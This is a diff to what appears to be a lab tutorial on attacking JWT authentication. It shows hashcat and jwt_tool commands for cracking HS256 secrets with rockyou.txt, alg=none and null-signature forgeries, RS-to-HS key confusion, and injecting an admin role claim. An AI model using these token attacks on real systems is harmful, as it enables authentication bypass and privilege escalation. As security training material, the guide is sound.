@@ -612,7 +612,7 @@ HS256, HS384, and HS512 automatically based on signature length.
 
 ```bash
 # One genuine captured token per line in the hash file
-printf '%s\n' 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0LWFjY3QtMDIiLCJyb2xlIjoidXNlciIsImV4cCI6MTc2NTU4NDAwMH0.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJVadQssw5c' > lab-token.txt
+printf '%s\n' 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0LWFjY3QtMDIiLCJyb2xlIjoidXNlciIsImV4cCI6MTc2NTU4NDAwMH0.fqfkMS8tjJq2k4IWI1Qiw94P95pfJYr0D9sVRKEP6aA' > lab-token.txt
 
 # Straight dictionary attack
 hashcat -m 16500 -a 0 lab-token.txt /usr/share/wordlists/rockyou.txt
@@ -650,10 +650,10 @@ against the token in the same run.
 
 ```bash
 # Dictionary crack against a captured token
-python3 jwt_tool.py eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0LWFjY3QtMDIiLCJyb2xlIjoidXNlciJ9.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJVadQssw5c -C -d /usr/share/wordlists/rockyou.txt
+python3 jwt_tool.py eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0LWFjY3QtMDIiLCJyb2xlIjoidXNlciJ9.gtqRWTFzLXgWQVwekJIDi1Zh_yA2P6rmA1KEz8k2cRU -C -d /usr/share/wordlists/rockyou.txt
 
 # Verify a single candidate secret against the token
-python3 jwt_tool.py eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0LWFjY3QtMDIiLCJyb2xlIjoidXNlciJ9.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJVadQssw5c -C -p 'your-256-bit-secret'
+python3 jwt_tool.py eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0LWFjY3QtMDIiLCJyb2xlIjoidXNlciJ9.gtqRWTFzLXgWQVwekJIDi1Zh_yA2P6rmA1KEz8k2cRU -C -p 'your-256-bit-secret'
 ```
 
 ### Secret provenance: where weak secrets actually come from
@@ -1072,28 +1072,29 @@ work. The modes that matter, with their actual flags:
 
 ```bash
 # Decode and fingerprint a token (also fingerprints likely hashcat mode)
-python3 jwt_tool.py <token>
+TOKEN='eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0LWFjY3QtMDIiLCJyb2xlIjoidXNlciJ9.gtqRWTFzLXgWQVwekJIDi1Zh_yA2P6rmA1KEz8k2cRU'
+python3 jwt_tool.py "$TOKEN"
 
 # Tamper mode: interactive claim/header editing, re-signs with a key you
-# supply with -p (password/secret) or --private-key
-python3 jwt_tool.py <token> -T
-python3 jwt_tool.py <token> -T -p 'your-256-bit-secret'
+# supply with -p (password/secret) or -pr (private key file)
+python3 jwt_tool.py "$TOKEN" -T
+python3 jwt_tool.py "$TOKEN" -T -p 'your-256-bit-secret'
 
 # Exploit: alg=none attack — emits none variants of the token
-python3 jwt_tool.py <token> -X a
+python3 jwt_tool.py "$TOKEN" -X a
 
 # Exploit: null signature — strips the signature, keeps the original alg
-python3 jwt_tool.py <token> -X n
+python3 jwt_tool.py "$TOKEN" -X n
 
 # Exploit: key confusion (RS->HS) — needs the target's public key file
-python3 jwt_tool.py <token> -X k -pk lab-public.pem
+python3 jwt_tool.py "$TOKEN" -X k -pk lab-public.pem
 
 # Inject claims non-interactively and sign the result with a known
 # secret (lab work): -I selects inject mode, -pc/-pv set payload claims
-python3 jwt_tool.py <token> -I -pc sub -pv test-acct-02 -pc role -pv admin -S hs256 -p 'lab-secret'
+python3 jwt_tool.py "$TOKEN" -I -pc sub -pv test-acct-02 -pc role -pv admin -S hs256 -p 'lab-secret'
 
 # Crack mode with a dictionary (see the cracking deep dive above)
-python3 jwt_tool.py <token> -C -d /usr/share/wordlists/rockyou.txt
+python3 jwt_tool.py "$TOKEN" -C -d /usr/share/wordlists/rockyou.txt
 ```
 
 Mode discipline: `-X a` and `-X n` output candidate tokens — they do not
